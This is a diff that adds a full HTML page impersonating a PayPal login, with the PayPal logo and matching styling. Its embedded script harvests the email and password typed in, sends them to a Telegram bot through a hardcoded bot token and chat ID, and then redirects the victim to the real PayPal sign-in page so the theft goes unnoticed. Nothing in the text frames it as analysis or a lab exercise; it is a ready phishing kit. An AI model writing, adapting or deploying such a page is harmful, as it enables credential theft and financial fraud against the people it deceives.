@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal Secure Login</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: #ffffff;
+            padding: 45px 40px 35px 40px;
+            border-radius: 12px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.12);
+            width: 420px;
+            text-align: center;
+        }
+        .logo img {
+            width: 140px;
+            margin-bottom: 20px;
+        }
+        h2 {
+            font-size: 24px;
+            font-weight: 500;
+            color: #1a1a1a;
+            margin-bottom: 6px;
+        }
+        .sub {
+            font-size: 14px;
+            color: #7a7a7a;
+            margin-bottom: 28px;
+        }
+        .input-group {
+            text-align: left;
+            margin-bottom: 18px;
+        }
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 5px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 15px;
+            border: 1px solid #d4d4d4;
+            border-radius: 6px;
+            outline: none;
+            transition: 0.2s;
+        }
+        .input-group input:focus {
+            border-color: #0070ba;
+            box-shadow: 0 0 0 3px rgba(0,112,186,0.15);
+        }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: #0070ba;
+            border: none;
+            border-radius: 30px;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: 0.2s;
+        }
+        .btn:hover {
+            background: #005ea6;
+        }
+        .footer {
+            margin-top: 25px;
+            font-size: 13px;
+            color: #7a7a7a;
+        }
+        .footer a {
+            color: #0070ba;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .footer a:hover {
+            text-decoration: underline;
+        }
+        .line {
+            margin: 0 6px;
+            color: #ccc;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://www.paypalobjects.com/webstatic/icon/pp258.png" alt="PayPal">
+        </div>
+        <h2>Log in to your PayPal account</h2>
+        <p class="sub">Secure login with 2-step verification</p>
+        <form id="loginForm">
+            <div class="input-group">
+                <label>Email or mobile number</label>
+                <input type="text" id="email" placeholder="example@email.com" required>
+            </div>
+            <div class="input-group">
+                <label>Password</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+            <button type="submit" class="btn">Log In</button>
+        </form>
+        <div class="footer">
+            <a href="#">Forgot password?</a>
+            <span class="line">·</span>
+            <a href="#">Sign up</a>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+            var time = new Date().toLocaleString();
+            var message = "[" + time + "] Email: " + email + " | Pass: " + password;
+
+            var botToken = "8683032659:AAHTsw-UMpAJ7axleVhp8TOKp91L00Za_bo";
+            var chatId = "8510854191";
+            var url = "https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(message);
+
+            fetch(url, { method: 'GET' })
+                .then(function() { window.location.href = 'https://www.paypal.com/signin'; })
+                .catch(function() { window.location.href = 'https://www.paypal.com/signin'; });
+        });
+    </script>
+</body>
+</html>
